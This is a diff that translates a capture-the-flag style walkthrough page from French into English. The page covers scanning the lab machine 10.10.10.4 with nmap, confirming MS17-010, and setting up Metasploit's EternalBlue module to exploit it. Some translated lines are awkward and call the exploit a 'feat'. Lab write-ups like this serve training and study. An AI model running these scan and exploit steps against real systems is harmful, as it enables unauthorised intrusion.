@@ -31,23 +31,23 @@ layout:
 * Eternalblue Exploitation (MS17-010) \[Triple Z Exploit]
 {% endhint %}
 
-## Reconnaissance
+## Recognition
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (2814).png" alt=""><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/{C7AD8C76-D8C3-4F1F-AAEF-0474008C8C4C}.png" alt=""><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.10.4 -oG allPorts
@@ -55,15 +55,15 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.10.4 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{5F8482C0-7066-44AA-83BF-D49B0FEDE417}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Open Port Analysis with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (135,139,445)
+Using the extractPorts function to in a concise format display open ports and copy them into the clipboard (135,139,445)
 
 <figure><img src="../../../.gitbook/assets/{BD1E2AE5-B04D-4C5E-BC20-8C6FDDD104D2}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port Version Scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p135,139,445 10.10.10.4 -oN targeted
@@ -73,28 +73,28 @@ nmap -sCV -p135,139,445 10.10.10.4 -oN targeted
 
 ## Eternalblue Exploitation - SMB \[MS17-010]
 
-L'analyse Nmap nous indique que le serveur cible exécute une version de Windows XP, ce qui nous permet de tenter l'exploitation de la vulnérabilité MS17-010.
+Nmap analysis tells us that the target server runs a version of Windows XP, allowing us to try to exploit the MS17-010 vulnerability.
 
-Nous lançons un scan Nmap pour vérifier la présence de cette vulnérabilité :
+We launch an Nmap scan to check the presence of this vulnerability:
 
 ```bash
 nmap --script "vuln and safe" -p445 10.10.10.4 -oN smbScan
 ```
 
-Ce scan confirme que la machine est vulnérable à MS17-010.
+This scan confirms that the machine is vulnerable to MS17-010.
 
 <figure><img src="../../../.gitbook/assets/{95C9F748-3BDD-4108-A0C9-342FEA968B50}.png" alt=""><figcaption></figcaption></figure>
 
 ### **Exploitation avec Metasploit**
 
-Nous recherchons l'exploit dans Metasploit :
+We're looking for the feat in Metasploit:
 
 ```
 msfconsole 
 search eternalblue 
 ```
 
-Nous sélectionnons le premier exploit listé :
+We select the first exploit listed:
 
 ```
 use 1
@@ -102,7 +102,7 @@ use 1
 
 <figure><img src="../../../.gitbook/assets/image (2815).png" alt=""><figcaption></figcaption></figure>
 
-Nous configurons les options :
+We configure the options:
 
 ```bash
 set RHOSTS 10.10.10.4
@@ -112,7 +112,7 @@ set LPORT 443
 
 <figure><img src="../../../.gitbook/assets/{F4CDB417-177D-4855-914B-48AF67C13A20}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Puis, nous lançons l'exploit :
+Then we launch the feat:
 
 <figure><img src="../../../.gitbook/assets/{682A1B28-A6D8-40E0-9CC3-C3ABB75BE752}.png" alt=""><figcaption></figcaption></figure>
 
